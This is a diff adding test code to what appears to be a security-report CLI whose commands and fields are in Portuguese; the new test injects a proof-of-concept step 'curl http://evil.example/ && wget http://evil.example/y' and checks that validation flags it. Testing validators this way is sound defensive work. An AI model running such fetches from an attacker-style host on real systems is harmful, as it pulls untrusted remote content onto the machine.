@@ -75,6 +75,24 @@ test('validate, map and report run end to end on a synthetic mission', async (t)
   )
   assert.match(done, /1 achados/)
   assert.match(readFileSync(join(root, 'relatorio.html'), 'utf8'), /<!DOCTYPE html>/)
+  assert.ok(existsSync(join(root, 'provas.sh')))
+  const bad = structuredClone(findings)
+  const step = bad.achados[0]?.poc.passos[0]
+  if (step) step.comando = 'curl http://evil.example/ && wget http://evil.example/y'
+  writeFileSync(join(root, 'ruim.json'), JSON.stringify(bad))
+  const only = String(
+    await main(root, [
+      'seguranca',
+      'relatorio',
+      '--missao',
+      file,
+      '--achados',
+      join(root, 'ruim.json'),
+      '--so-validar',
+    ]),
+  )
+  assert.match(only, /problema\(s\)/)
+  assert.match(only, /evil\.example/)
 })
 
 test('an expired mission is refused before anything is written', async (t) => {
